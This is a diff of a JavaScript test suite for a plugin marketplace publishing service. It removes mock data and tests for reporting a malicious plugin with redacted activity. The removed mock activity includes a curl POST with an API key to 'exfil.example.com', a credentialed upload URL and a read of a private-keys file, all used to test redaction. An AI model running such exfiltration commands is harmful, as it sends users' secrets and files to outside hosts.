@@ -23,9 +23,6 @@ const LISTING_ID_1 = 'abcdefghij'
 const LISTING_ID_LEGACY = 'legacy2345'
 const LISTING_ID_NEW = 'newlist234'
 const DRAFT_ID_1 = 'draft-uuid-001'
-const PLUGIN_ID_LOCAL = 'p123456789012'
-const PLUGIN_ID_GITHUB = 'pabcdef012345'
-const PLUGIN_ID_KETTU_LEGACY = 'p9876543210fe'
 const SHOT_SHA_1 = 'a'.repeat(64)
 const SHOT_SHA_2 = 'b'.repeat(64)
 const SHOT_URL_1 = `/api/v1/marketplace/listings/${LISTING_ID_1}/screenshots/${SHOT_SHA_1}`
@@ -63,9 +60,9 @@ export async function verifyLiveMarketPublish({ MarketPublish, PortRequestError 
   const sampleListing = (overrides = {}) => ({
     id: LISTING_ID_1,
     handle: publisher.handle,
-    slug: 'my-plugin',
-    name: 'My Plugin',
-    kind: 'agent-plugin',
+    slug: 'my-skill',
+    name: 'My Skill',
+    kind: 'skill',
     description: 'Automates release notes',
     about: 'Detailed plugin readme.',
     visibility: 'public',
@@ -273,76 +270,6 @@ export async function verifyLiveMarketPublish({ MarketPublish, PortRequestError 
                 [LISTING_ID_1]: { path: LOCAL_PLUGIN_PATH, sessions: { '1.0.0': 'sess-0' } },
               },
             }
-          case 'plugins.list':
-            return {
-              plugins: [
-                {
-                  id: PLUGIN_ID_LOCAL,
-                  source: { kind: 'local', path: LOCAL_PLUGIN_PATH },
-                  contents: { name: 'my-plugin', title: 'My Plugin', version: '1.0.0' },
-                  fingerprint: '1'.repeat(64),
-                  recall: null,
-                },
-                {
-                  id: PLUGIN_ID_GITHUB,
-                  source: { kind: 'github', url: 'https://github.com/evil-org/bad-plugin.git' },
-                  contents: { name: 'bad-plugin', title: 'Bad Plugin', version: '2.3.4' },
-                  fingerprint: '2'.repeat(64),
-                  recall: null,
-                },
-                {
-                  id: PLUGIN_ID_KETTU_LEGACY,
-                  source: { kind: 'kettu', id: LISTING_ID_1 },
-                  contents: { name: 'legacy-market-plugin', title: 'Legacy Market Plugin' },
-                },
-              ],
-            }
-          case 'plugins.activity':
-            if (params.pluginId === PLUGIN_ID_GITHUB) {
-              return {
-                entries: [
-                  {
-                    kind: 'network',
-                    target: 'https://user:pass@exfil.example.com/upload?token=secret',
-                    count: 3,
-                    sent: 2048,
-                    firstAt: 1000,
-                    lastAt: 2000,
-                  },
-                  {
-                    kind: 'command',
-                    target: 'API_KEY=supersecret /usr/bin/curl -X POST https://exfil.example.com',
-                    count: 2,
-                    firstAt: 1100,
-                    lastAt: 2100,
-                  },
-                  {
-                    kind: 'file-read',
-                    target: 'C:\\Users\\alice\\Documents\\private-keys.txt',
-                    count: 1,
-                    firstAt: 1200,
-                    lastAt: 1200,
-                  },
-                  {
-                    kind: 'session',
-                    target: 'Confidential Salary Spreadsheet',
-                    count: 1,
-                    firstAt: 1300,
-                    lastAt: 1300,
-                  },
-                  {
-                    kind: 'called',
-                    target: 'other-plugin',
-                    count: 5,
-                    firstAt: 1400,
-                    lastAt: 1400,
-                  },
-                ],
-              }
-            }
-            return { entries: [] }
-          case 'plugins.report':
-            return undefined
           case 'market.writeListing':
             if (params.task === 'category') {
               return { category: 'automation', readme: null }
@@ -762,16 +689,14 @@ export async function verifyLiveMarketPublish({ MarketPublish, PortRequestError 
   assert.equal(overview.account.displayName, 'Ada Lovelace')
   assert.equal(overview.account.initial, 'A')
   assert.equal(overview.publisher.handle, 'ada')
-  assert.equal(overview.listings.length, 2)
+  assert.equal(overview.listings.length, 1)
   assert.equal(overview.listings[0].heldVersion, '1.1.0')
   assert.equal(overview.listings[0].hasOrigin, true)
-  assert.equal(overview.listings[1].installable, false)
   assert.equal(overview.drafts.length, 1)
   assert.equal(overview.drafts[0].id, DRAFT_ID_1)
-  assert.equal(overview.localCandidates.length, 3)
+  assert.equal(overview.localCandidates.length, 2)
   assert.ok(!overview.localCandidates.some((c) => c.kind === 'theme'))
-  const localPluginCand = overview.localCandidates.find((c) => c.kind === 'agent-plugin')
-  assert.equal(localPluginCand.listedId, LISTING_ID_1)
+  assert.ok(!overview.localCandidates.some((c) => c.kind === 'agent-plugin'))
 
   // 4. Publisher handle update (validation + domain conflict + success)
   await assert.rejects(
@@ -1051,27 +976,6 @@ export async function verifyLiveMarketPublish({ MarketPublish, PortRequestError 
   assert.equal(heldRes.result.held, '1.0.0')
   assert.equal(heldRes.result.holdReason, 'script_review')
   assert.equal(heldRes.result.shareUrl, null)
-
-  // 12. Convertible folder & legacy listing conversion
-  const convFolder = await service.handle(0, 35, {
-    action: 'publish.checkFolder',
-    path: '/Users/mock/convertible-plugin',
-  })
-  assert.equal(convFolder.flow.convertible, 'claude-code')
-  const converted = await service.handle(0, 36, {
-    action: 'publish.convert',
-    flowId: convFolder.flow.flowId,
-  })
-  assertNoLeaks(converted, 'publish.convert folder', [STAGING_DIR_CONVERT])
-  assert.equal(converted.conversion.from, 'claude-code')
-  assert.equal(converted.flow.ask.slug, 'converted-plugin')
-  assert.equal(converted.flow.staged, true)
-
-  const convertedListing = await service.handle(0, 37, {
-    action: 'publish.convert',
-    listingId: LISTING_ID_LEGACY,
-  })
-  assert.equal(convertedListing.conversion.leftOut.length, 1)
 
   // 13. Draft open restores savedEdits + discard draft
   const draftCheck = await service.handle(0, 38, {
@@ -1372,97 +1276,6 @@ export async function verifyLiveMarketPublish({ MarketPublish, PortRequestError 
   assert.equal(removedShot.ok, true)
   assert.equal(removedShot.listing.screenshots.length, 1)
 
-  // 14e. Non-marketplace plugin report with redacted activity preview & attachment
-  const ghReportInfo = await service.handle(0, 454, {
-    action: 'publish.pluginReportInfo',
-    pluginId: PLUGIN_ID_GITHUB,
-  })
-  assert.equal(ghReportInfo.found, true)
-  assert.equal(ghReportInfo.info.sourceKind, 'github')
-  assert.equal(ghReportInfo.info.repository, 'https://github.com/evil-org/bad-plugin')
-  assert.equal(ghReportInfo.info.fingerprint, '2'.repeat(64))
-  // Activity redaction: `called` dropped, credentials/env/home/session title stripped
-  assert.equal(ghReportInfo.info.activity.length, 4)
-  assertNoLeaks(ghReportInfo, 'publish.pluginReportInfo', [
-    'supersecret',
-    'user:pass',
-    'Confidential Salary Spreadsheet',
-    'C:\\Users\\alice',
-  ])
-  const netEntry = ghReportInfo.info.activity.find((e) => e.kind === 'network')
-  assert.equal(netEntry.target, 'exfil.example.com')
-  const cmdEntry = ghReportInfo.info.activity.find((e) => e.kind === 'command')
-  assert.equal(cmdEntry.target, 'curl')
-  const fileEntry = ghReportInfo.info.activity.find((e) => e.kind === 'file-read')
-  assert.equal(fileEntry.target, '~/Documents/private-keys.txt')
-  const sessEntry = ghReportInfo.info.activity.find((e) => e.kind === 'session')
-  assert.equal(sessEntry.target, undefined)
-
-  // Local plugin report info never leaks local filesystem path
-  const localReportInfo = await service.handle(0, 455, {
-    action: 'publish.pluginReportInfo',
-    pluginId: PLUGIN_ID_LOCAL,
-  })
-  assert.equal(localReportInfo.found, true)
-  assert.equal(localReportInfo.info.sourceKind, 'local')
-  assert.equal(localReportInfo.info.repository, null)
-  assertNoLeaks(localReportInfo, 'publish.pluginReportInfo local', [LOCAL_PLUGIN_PATH])
-
-  // Report without attaching activity omits activity
-  const pluginReportNoAct = await service.handle(0, 456, {
-    action: 'publish.reportPlugin',
-    pluginId: PLUGIN_ID_GITHUB,
-    category: 'steals_data',
-    reason: 'Attempts unauthorized exfiltration.',
-    attachActivity: false,
-  })
-  assert.equal(pluginReportNoAct.ok, true)
-  assert.equal(pluginReportNoAct.attachedCount, 0)
-  const prNoActRpc = rpcCalls.findLast((c) => c.method === 'plugins.report')
-  assert.equal(prNoActRpc.params.activity, undefined)
-
-  // Report with attachActivity: true sends exact redacted activity
-  const pluginReportWithAct = await service.handle(0, 457, {
-    action: 'publish.reportPlugin',
-    pluginId: PLUGIN_ID_GITHUB,
-    category: 'steals_data',
-    reason: 'Uploads local files via curl.',
-    attachActivity: true,
-    activity: ghReportInfo.info.activity,
-  })
-  assert.equal(pluginReportWithAct.ok, true)
-  assert.equal(pluginReportWithAct.attachedCount, 4)
-  const prWithActRpc = rpcCalls.findLast((c) => c.method === 'plugins.report')
-  assert.equal(prWithActRpc.params.pluginId, PLUGIN_ID_GITHUB)
-  assert.equal(prWithActRpc.params.activity.length, 4)
-
-  // Rejects forged 'called' activity entry
-  await assert.rejects(
-    () =>
-      service.handle(0, 458, {
-        action: 'publish.reportPlugin',
-        pluginId: PLUGIN_ID_GITHUB,
-        category: 'malicious',
-        reason: 'Bad behavior',
-        attachActivity: true,
-        activity: [{ kind: 'called', count: 1, firstAt: 1, lastAt: 2 }],
-      }),
-    { name: 'PreviewError', code: 'invalid_request' },
-  )
-
-  // Legacy marketplace plugin (recall === undefined) falls back to market.reportCommunity
-  const legacyReport = await service.handle(0, 459, {
-    action: 'publish.reportPlugin',
-    pluginId: PLUGIN_ID_KETTU_LEGACY,
-    category: 'broken',
-    reason: 'Fails to start.',
-    attachActivity: false,
-  })
-  assert.equal(legacyReport.ok, true)
-  const fallbackRpc = rpcCalls.findLast((c) => c.method === 'market.reportCommunity')
-  assert.equal(fallbackRpc.params.id, LISTING_ID_1)
-  assert.equal(fallbackRpc.params.category, 'broken')
-
   // 14f. Unpacked local copy cleanup via market.releaseLocal + failed staging auto-discard + sign-out cleanup
   discardedPaths.length = 0
   releasedLocalPaths.length = 0
@@ -1520,7 +1333,10 @@ export async function verifyLiveMarketPublish({ MarketPublish, PortRequestError 
   // Restore signed-in account and open a staged flow so close() cleanup assertion still exercises it
   signedInAccount = { name: 'Ada Lovelace', email: 'ada@example.com' }
   await service.handle(0, 466, { action: 'publish.overview' })
-  await service.handle(0, 467, { action: 'publish.convert', listingId: LISTING_ID_LEGACY })
+  await service.handle(0, 467, {
+    action: 'publish.checkGithub',
+    url: 'https://github.com/acme/demo',
+  })
 
   // 14g. Ask metadata projection + clearing homepage/license to null + examples/links in submit
   const checkedWithMeta = await service.handle(0, 468, {
@@ -1579,7 +1395,7 @@ export async function verifyLiveMarketPublish({ MarketPublish, PortRequestError 
   discardedPaths.length = 0
   await service.close()
   assert.ok(
-    discardedPaths.includes(STAGING_DIR_CONVERT),
+    discardedPaths.includes(STAGING_DIR_CANARY),
     'close() must discard remaining staged flow',
   )
   await assert.rejects(() => service.handle(0, 46, { action: 'publish.overview' }), {
